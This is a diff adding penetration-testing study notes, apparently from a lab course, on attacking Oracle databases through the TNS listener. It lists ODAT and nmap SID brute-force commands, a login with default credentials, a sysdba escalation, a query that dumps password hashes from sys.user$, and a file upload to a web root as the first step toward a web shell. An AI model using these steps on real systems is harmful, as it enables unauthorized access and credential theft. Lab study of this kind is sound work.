@@ -150,14 +150,122 @@ excluded from execution.
 
 
                       | FOOTPRINTING |
-===setup===
-Before we can enumerate the TNS listener and interact with it, we
-need to download a few packages and tools
+===ODAT===
+Oracle Database Attacking Tool (ODAT) is an open-source penetration
+testing tool written in Python and designed to enumerate and 
+exploit vulnerabilities in Oracle databases. It can be used to
+identify and exploit various security flaws in Oracle databases, 
+including SQL injection, remote code execution, and privilege
+escalation.
 
 *Setting up - ODAT*
 []$ sudo apt update && sudo apt install odat
-OR
+OR??
 []$ sudo apt-get update
 sudo apt-get install -y build-essential python3-dev libaio1
 
+*testing*
+[]$ odat -h
+OR
+[]$ ./odat.py -h
 
+We can use the odat.py tool to perform a variety of scans to 
+enumerate and gather information about the Oracle database services
+and its components. Those scans can retrieve database names,
+versions, running processes, user accounts, vulnerabilities, 
+misconfigurations, etc
+
+*RUNNING THEM ALL*
+[]$ ./odat.py all -s <ip>
+OR
+[]$ odat all -s <ip>
+
+===NMAP===
+sudo nmap -p1521 -sV 10.129.204.235 --open (only shows open ports)
+
+*SIDs*
+In Oracle RDBMS, a System Identifier (SID) is a unique name that 
+identifies a particular database instance. It can have multiple
+instances, each with its own System ID. An instance is a set of 
+processes and memory structures that interact to manage the 
+database's data. When a client connects to an Oracle database
+, it specifies the database's SID along with its connection 
+string. The client uses this SID to identify which database 
+instance it wants to connect to. Suppose the client does not 
+specify a SID. Then, the default value defined in the tnsnames.ora 
+file is used.
+The SIDs are an essential part of the connection process, as it
+identifies the specific instance of the database the client 
+wants to connect to. If the client specifies an incorrect SID,
+the connection attempt will fail.
+
+*guessing SIDs*
+Therefore we can use tools like nmap, hydra, odat, and others. 
+
+*Nmap - SID Bruteforcing*
+[]$ sudo nmap -p1521 -sV <ip> --open --script oracle-sid-brute
+
+
+===SQLplus===
+
+*SETUP*
+[]$ sudo apt update && sudo apt install oracle-instantclient-sqlplus
+
+If you come across the following error sqlplus: error while loading
+shared libraries: libsqlplus.so: cannot open shared object file:
+No such file or directory, please execute the below, taken 
+from here: https://stackoverflow.com/questions/27717312/sqlplus-error-while-loading-shared-libraries-libsqlplus-so-cannot-open-shared
+
+[]$ sudo sh -c "echo /usr/lib/oracle/12.2/client64/lib > /etc/ld.so.conf.d/oracle-instantclient.conf";sudo ldconfig
+
+*TESTING*
+[]$ sqlplus -v
+
+*LOGIN WITH CREDS.*
+[]$ sqlplus <user>/<pass>@<ip>/<SID>
+EX: []$ sqlplus scott/tiger@10.129.204.235/XE
+
+=COMMANDS=
+There are many SQLplus commands that we can use to enumerate the 
+database manually: https://docs.oracle.com/cd/E11882_01/server.112/e41085/sqlqraa001.htm#SQLQR985
+
+*list all available tables in the current database:
+SQL> select table_name from all_tables;
+
+*show user privileges:
+SQL> select * from user_role_privs;
+(ADM means admin in the output, NO means they arn't an admin)
+
+*log in as the System Database Admin*
+We can try using this account to log in as the System
+Database Admin (sysdba) from our command line, giving us 
+higher privileges:
+
+[]$ sqlplus <user>/<password>@<ip>/<SID> as sysdba
+
+We can follow many approaches once we get access to an Oracle
+database. It highly depends on the information we have and the 
+entire setup. However, we can not add new users or make any
+modifications.
+
+*extracting password hashes*
+SYS.USER$ is a core internal data dictionary base table 
+that stores information about every database user and role.
+The query for this would look like the following:
+[]$ select name, password from sys.user$;
+
+*uploading a web shell*
+Another option is to upload a web shell to the target. However, 
+this requires the server to run a web server, and we need to 
+know the exact location of the root directory for the webserver. 
+Nevertheless, if we know what type of system we are dealing with,
+we can try the default paths, which are:
+Linux:	/var/www/html
+Windows:	C:\inetpub\wwwroot
+
+TESTING UPLOAD FUNCTIONALITY EX.:
+[/htb]$ echo "Oracle File Upload Test" > testing.txt
+[/htb]$ odat utlfile -s 10.129.204.235 -d XE -U scott -P tiger --sysdba --putFile C:\\inetpub\\wwwroot testing.txt ./testing.txt
+
+Then we can test if the file upload approach worked with curl:
+[]$ curl -X GET http://10.129.204.235/testing.txt
